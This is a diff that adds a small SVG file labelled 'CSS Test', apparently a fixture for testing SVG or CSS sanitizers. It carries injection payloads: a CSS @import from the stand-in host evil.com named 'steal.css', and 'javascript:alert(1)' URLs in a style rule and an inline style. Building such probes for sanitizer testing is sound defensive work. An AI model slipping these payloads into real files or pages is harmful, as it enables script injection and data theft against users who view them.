@@ -1,0 +1,8 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="500" height="500">
+<style>
+@import url("https://evil.com/steal.css");
+rect { background: url("javascript:alert(1)"); }
+</style>
+<rect width="500" height="500" style="background:url(javascript:alert(1))"/>
+<text x="10" y="50" font-size="30">CSS Test</text>
+</svg>
